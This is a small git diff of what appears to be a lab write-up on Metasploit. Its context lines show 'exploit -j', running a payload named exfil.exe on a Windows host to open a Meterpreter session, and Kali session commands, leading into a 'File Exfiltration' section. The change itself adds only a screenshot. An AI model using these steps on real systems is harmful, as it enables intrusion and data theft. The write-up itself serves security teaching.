@@ -260,7 +260,6 @@ exploit -j
 ```
 <img width="782" height="490" alt="image" src="https://github.com/user-attachments/assets/828fb914-42ed-4865-acc4-f9d6c1716c73" />
 
-
 3. Run the payload on window in order to start a session on Meterpreter 
 ```
 .\exfil.exe 
@@ -270,6 +269,8 @@ Enter the new session on kali
 sessions -1 
 sessions -i 1
 ```
+
+<img width="792" height="205" alt="image" src="https://github.com/user-attachments/assets/401af217-523b-4af4-93bb-10440121e5ff" />
 
 ### Part B: File Exfiltration 
 ---
